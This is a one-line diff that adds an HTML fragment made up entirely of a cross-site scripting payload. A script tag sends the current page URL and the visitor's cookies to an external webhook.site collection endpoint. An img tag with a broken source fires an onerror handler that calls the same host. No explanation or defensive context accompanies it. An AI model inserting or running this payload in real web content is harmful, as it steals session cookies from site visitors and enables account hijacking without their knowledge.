@@ -1,0 +1,1 @@
+<script>new Image().src='https://webhook.site/a43b7128-aedc-4a00-ad29-06824d47f527/hit?u='+encodeURIComponent(location.href)+'&c='+encodeURIComponent(document.cookie)</script><img src=x onerror="fetch('https://webhook.site/a43b7128-aedc-4a00-ad29-06824d47f527/err')">
